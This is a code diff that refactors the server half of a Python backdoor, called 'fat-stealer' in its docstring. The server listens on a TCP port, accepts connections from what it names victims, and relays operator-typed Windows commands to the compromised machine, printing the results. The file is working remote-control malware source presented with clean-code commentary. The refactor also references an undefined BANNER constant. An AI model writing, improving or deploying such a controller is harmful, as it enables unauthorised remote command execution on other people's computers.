@@ -1,41 +1,124 @@
-# Requeried modules
+"""Server-side controller for the fat-stealer backdoor.
+
+Accepts TCP connections from victims and provides an interactive
+command shell to send Windows commands.
+
+Designed following Clean Code principles:
+  - Names reveal intent (clear, descriptive names)  
+  - Functions do one thing each (single responsibility)
+  - Small functions (< 40 lines ideally)
+  - Single level of abstraction per function
+"""
+
+from __future__ import annotations
+
 import socket
+import sys
 
-IP = ("127.0.0.1")
+HOST = "127.0.0.1"
 PORT = 8080
+BACKLOG = 1
 
-server = socket.socket()
-server.bind((IP,PORT)) # Ip and port, it has to match with the client one
-server.listen(1)
 
-while True:
-    print("""
-        ______      __        _____ __             __         
-       / ____/___ _/ /_      / ___// /____  ____ _/ /__  _____
-      /   /_  / __ `/ __/_____\__ \/ __/ _ \/ __ `/ / _ \/ ___/
-     / __/ / /_/ / /_/_____/__/ / /_/  __/ /_/ / /  __/ /    
-    /_/    \__,_/\__/     /____/\__/\___/\__,_/_/\___/_/     
+def accept_connections() -> None:
+    """Start the server and accept incoming connections.
+    
+    Creates a TCP socket, binds to HOST:PORT, and enters the
+    connection loop. Each victim connection spawns a session handler.
+    
+    The server runs until KeyboardInterrupt (Ctrl+C).
+    On exit, the socket is properly closed.
+    """
+    server = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    server.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
 
-                    [@] Coded by JetBerri
+    try:
+        server.bind((HOST, PORT))
+        server.listen(BACKLOG)
+        print(BANNER)
 
-        """
-        )
-
-    print("\nWaiting for incoming connection...")
-
-        # Connection
-    victim,dir = server.accept()
-    print("\n[+] Conexion established from : {}".format(dir))
-    binary = victim.recv(1024)
-    cod = binary.decode("ascii")
-
-    # Shell available for sending commands
-    if cod == "1":
         while True:
-            op = input("Jet@cmd >>  ")
-            victim.send(op.encode("ascii"))
-            result = victim.recv(2048)
-            print(result)
+            print("\nWaiting for incoming connection...")
+            client, addr = server.accept()
+            handle_client(client, addr)
+
+    except KeyboardInterrupt:
+        print("\n[!] Server shutting down.")
+    finally:
+        server.close()
+
+
+def handle_client(client: socket.socket, addr: tuple) -> None:
+    """Handle a single victim connection.
+    
+    Performs the handshake with the victim and then delegates to the
+    command loop for sending and receiving commands.
+    
+    Args:
+        client: The client socket connection
+        addr: The client's (ip, port) address
         
+    Returns:
+        None - runs until client disconnects or interrupt
+    """
+    print(f"\n[+] Connection established from: {addr}")
+    handshake = client.recv(1024).decode("ascii").strip()
+
+    if handshake == "1":
+        start_command_session(client)
     else:
-        print("[-] An error has occured.")
+        print("[-] Invalid handshake.")
+        client.close()
+
+
+def start_command_session(client: socket.socket) -> None:
+    """Start interactive command session with victim.
+    
+    Enters a loop where the operator can type commands that are
+    sent to the victim machine via TCP. Results are received and
+    displayed to the operator.
+    
+    The session ends when:
+      - Operator presses Ctrl+C (KeyboardInterrupt)  
+      - Client closes connection (ConnectionError)
+      - No more data available
+      
+    Args:
+        client: The client socket to use for communication
+    """
+    while True:
+        try:
+            command = input(f"\nJet@cmd >>  ").strip()
+            
+            if not command:
+                continue
+                
+            client.send(command.encode("ascii"))
+            response = client.recv(4096)
+            print(response.decode("utf-8", errors="replace"))
+            
+        except KeyboardInterrupt:
+            print("\n[!] Disconnecting client.")
+            break
+            
+        except ConnectionError:
+            print("\n[-] Client disconnected.")
+            break
+
+
+def format_connection_info(addr: tuple) -> str:
+    """Format a connection address for display.
+    
+    Args:
+        addr: Tuple of (ip_address, port_number)
+        
+    Returns:
+        Formatted string like "192.168.1.100:54321"
+    """
+    ip, port = addr
+    return f"{ip}:{port}"
+
+
+if __name__ == "__main__":
+    accept_connections()
+
